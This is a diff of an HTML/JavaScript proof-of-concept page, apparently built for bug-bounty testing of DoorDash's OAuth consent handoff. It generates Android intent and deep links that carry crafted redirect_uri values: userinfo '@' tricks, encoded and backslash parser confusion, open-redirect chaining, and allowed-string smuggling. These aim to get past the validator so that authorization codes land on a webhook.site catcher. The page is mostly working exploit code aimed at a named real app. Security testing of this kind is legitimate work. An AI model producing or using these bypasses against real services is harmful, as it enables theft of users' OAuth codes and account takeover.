@@ -3,76 +3,68 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>H1 consent redirect_uri test</title>
+<title>H1 redirect_uri bypass (webhook.site only)</title>
 <style>
   body{font-family:system-ui,Arial,sans-serif;margin:16px;line-height:1.5;background:#111;color:#eee}
   h2{margin:18px 0 6px;font-size:17px}
-  h3{margin:14px 0 4px;font-size:14px;color:#9cf}
+  h3{margin:16px 0 4px;font-size:14px;color:#9cf}
   input{width:100%;padding:10px;font-size:14px;box-sizing:border-box;background:#222;color:#eee;border:1px solid #444;border-radius:8px}
   button{margin-top:10px;padding:10px 14px;font-size:14px;background:#2d7;color:#000;border:0;border-radius:8px}
   a.link{display:block;padding:12px;margin:8px 0;background:#1d1d1d;border:1px solid #333;border-radius:10px;color:#6cf;text-decoration:none;word-break:break-all;font-size:13px}
   a.ctrl{border-color:#574;color:#bd9}
-  .note{font-size:12px;color:#999;margin:4px 0 0}
-  .tag{display:inline-block;font-size:11px;padding:1px 6px;border-radius:6px;background:#333;color:#ccc;margin-right:6px}
+  a.byp{border-color:#744;color:#f9a}
+  .note{font-size:12px;color:#999;margin:2px 0 6px}
+  .val{font-size:11px;color:#777;word-break:break-all;margin:-4px 0 8px}
 </style>
 </head>
 <body>
-<h2>H1 test: /auth/handoff/consent redirect_uri</h2>
-<p class="note">1) Paste your webhook.site catcher URL. 2) Tap Generate. 3) Tap the MAIN links one by one. Watch the app screen AND your webhook inbox. A hit with <b>?code=</b> landing on your catcher = confirmed. Use the CONTROL link to prove the flow reaches a real consent/authorize page.</p>
+<h2>H1 redirect_uri bypass (no server, webhook.site only)</h2>
+<p class="note">Server rejected a plain external redirect ("Redirect Uri is not matching client file"). These links try to fool that validator while the code still lands on YOUR webhook token as a query param. Registered-allowed value is <b>http://www.doordash.com/androidrules/</b>. Paste your webhook.site URL and tap Generate.</p>
 
 <input id="r" placeholder="https://webhook.site/your-token"
-       value="https://webhook.site/8df145c6-448d-4da7-9fa5-49d13e23b407">
+       value="https://webhook.site/5cd39f63-34a4-45ae-b787-a75403be2bb3">
 <button onclick="gen()">Generate links</button>
 
 <div id="out"></div>
 
 <script>
 function enc(s){return encodeURIComponent(s);}
-function mk(label, href, cls, note){
-  var a=document.createElement('a');
-  a.className='link'+(cls?(' '+cls):'');
-  a.href=href; a.textContent=label;
-  var d=document.createElement('div'); d.className='note'; d.textContent=note||'';
-  var wrap=document.createElement('div'); wrap.appendChild(a); if(note) wrap.appendChild(d);
-  return wrap;
+var P='/auth/handoff/consent';
+var ALLOW='http://www.doordash.com/androidrules/';
+
+function dl(V){
+  return 'intent://www.doordash.com'+P+'?redirect_uri='+enc(V)+'&dd_context=poc#Intent;scheme=https;package=com.dd.doordash;end';
 }
+function row(out,label,V,cls){
+  var a=document.createElement('a'); a.className='link '+(cls||''); a.href=dl(V); a.textContent=label;
+  var d=document.createElement('div'); d.className='val'; d.textContent='redirect_uri = '+V;
+  out.appendChild(a); out.appendChild(d);
+}
+function H(out,t){var h=document.createElement('h3');h.innerHTML=t;out.appendChild(h);}
+
 function gen(){
   var R=document.getElementById('r').value.trim();
+  var rest=R.replace(/^https?:\/\//,'');            // webhook.site/token  (real destination)
   var out=document.getElementById('out'); out.innerHTML='';
-  var P='/auth/handoff/consent';
-  var q='redirect_uri='+enc(R)+'&dd_context=poc';
-  var qLegit='redirect_uri='+enc('http://www.doordash.com/androidrules/')+'&dd_context=poc';
 
-  function H(t){var h=document.createElement('h3');h.innerHTML=t;out.appendChild(h);}
+  H(out,'CONTROL + reference');
+  row(out,'C1 legit androidrules (should reach consent, not 404)', ALLOW,'ctrl');
+  row(out,'M1 plain external (already rejected)', R,'');
 
-  H('MAIN — attacker redirect (the bug test)');
-  out.appendChild(mk('1 intent https (forces app to open https path)',
-    'intent://www.doordash.com'+P+'?'+q+'#Intent;scheme=https;package=com.dd.doordash;end',
-    '', 'Best bet. Opens app, loads identity.doordash.com/auth/handoff/consent with YOUR redirect_uri.'));
-  out.appendChild(mk('2 custom scheme (authority x, keeps full /auth path)',
-    'doordash://x'+P+'?'+q, '', 'doordash://x/auth/handoff/consent -> getPath = /auth/handoff/consent'));
-  out.appendChild(mk('3 intent doordash scheme',
-    'intent://x'+P+'?'+q+'#Intent;scheme=doordash;package=com.dd.doordash;end','',''));
-  out.appendChild(mk('4 com.dd.doordash scheme',
-    'com.dd.doordash://x'+P+'?'+q,'',''));
-  out.appendChild(mk('5 https direct (may open browser if applink not matched)',
-    'https://www.doordash.com'+P+'?'+q,'',''));
-
-  H('CONTROL — legit redirect (should NOT 404; proves the flow works)');
-  out.appendChild(mk('C1 intent https + androidrules redirect',
-    'intent://www.doordash.com'+P+'?'+qLegit+'#Intent;scheme=https;package=com.dd.doordash;end',
-    'ctrl','If this reaches a consent/sign-in page or redirects to doordash.com/androidrules, the flow is alive and the server simply validated redirect_uri on the MAIN links.'));
-  out.appendChild(mk('C2 custom scheme + androidrules redirect',
-    'doordash://x'+P+'?'+qLegit,'ctrl',''));
-
-  H('BONUS — other authorize endpoints (lower priority)');
-  out.appendChild(mk('B1 handler/providers path',
-    'doordash://x/oauth2/v1/handoff/handler?'+q,'','Tests whether a different path routes; likely 404, included for completeness.'));
-  out.appendChild(mk('B2 identity-experience path',
-    'doordash://x/identity-experience/v1/handoff/par?'+q,'',''));
+  H(out,'BYPASS - all of these land the code on YOUR webhook token');
+  row(out,'B1 allowed string in query (beats "contains" check)', R+'?x='+ALLOW,'byp');
+  row(out,'B2 userinfo @ (real host = your webhook)', 'https://www.doordash.com@'+rest,'byp');
+  row(out,'B3 userinfo @ + allowed string (beats host AND contains check)', 'https://www.doordash.com@'+rest+'?x='+ALLOW,'byp');
+  row(out,'B4 encoded @ (%40)', 'https://www.doordash.com%40'+rest,'byp');
+  row(out,'B5 backslash @ (parser confusion)', 'https://www.doordash.com\\@'+rest,'byp');
+  row(out,'B6 double-encoded slash + @', 'https://www.doordash.com%252f@'+rest,'byp');
+  row(out,'B7 path-smuggle @ with androidrules in userinfo', 'https://www.doordash.com/androidrules@'+rest,'byp');
+  row(out,'B8 open-redirect next= on allowed path', ALLOW+'?next='+R,'byp');
+  row(out,'B9 open-redirect redirect_uri= on allowed path', ALLOW+'?redirect_uri='+R,'byp');
+  row(out,'B10 allowed string in fragment (watch address bar, code lands in #)', R+'#'+ALLOW,'byp');
 
   var tip=document.createElement('p'); tip.className='note';
-  tip.innerHTML='Watch for: (a) app opens a consent / "share account" / sign-in screen, (b) a full-screen Whitelabel/404 (wrong path), (c) a new webhook request with <b>?code=</b> (JACKPOT), or (d) it bounces to doordash.com/androidrules (redirect followed, note if code present).';
+  tip.innerHTML='Tap each B link, then refresh your webhook inbox. A new request with <b>?code=</b> = that bypass worked (note which B#). If every one shows "Redirect Uri is not matching client file", the validator holds and H1 is closed. B8/B9 may send the code to doordash.com first; B10 puts it in the fragment so you watch the address bar rather than the webhook.';
   out.appendChild(tip);
 }
 gen();
